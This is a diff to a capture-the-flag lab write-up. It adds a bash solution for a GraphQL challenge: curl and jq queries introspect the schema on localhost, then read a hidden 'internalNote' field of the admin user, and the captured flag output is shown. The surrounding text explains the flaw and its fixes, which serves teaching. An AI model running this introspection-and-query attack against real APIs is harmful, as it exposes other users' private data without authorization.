@@ -132,6 +132,42 @@ $ python3 solves/s35_graphql.py
 
 **Why it works:** GraphQL makes *every* field and resolver part of the public surface. Without per-resolver authorization, any client can ask for anything the schema defines. Fixes: authorization in resolvers (or field-level directives), disable introspection in production, and don't expose internal fields.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s35 -->
+_File: `challenges/web/scripts/lab/solves/s35_graphql.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 35 GraphQL from a Kali terminal: introspection with curl + jq, then query the hidden field for another user.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+U=http://localhost:5000/graphql
+q() { jq -n --arg q "$1" '{query:$q}' | curl -s -H 'Content-Type: application/json' -d @- $U; }
+q '{ me { id username } }'; echo
+q '{ __schema { queryType { fields { name args { name } } } } }' | jq -c '.data.__schema.queryType.fields'
+q '{ __type(name: "User") { fields { name } } }' | jq -c '[.data.__type.fields[].name]'
+q '{ user(id: 1) { id username internalNote } }' | tee /tmp/wk/w35; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w35 | head -1)"
+```
+<!-- END demo-kali s35 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s35 -->
+```text
+$ bash solves/s35_graphql.sh
+{"data":{"me":{"id":2,"username":"alice"}}}
+
+[{"args":[],"name":"me"},{"args":[{"name":"id"}],"name":"user"}]
+["id","username","internalNote"]
+{"data":{"user":{"id":1,"internalNote":"FLAG{introspection_reveals_hidden_fields}","username":"admin"}}}
+
+[+] FLAG: FLAG{introspection_reveals_hidden_fields}
+```
+<!-- END demo-kali-output s35 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
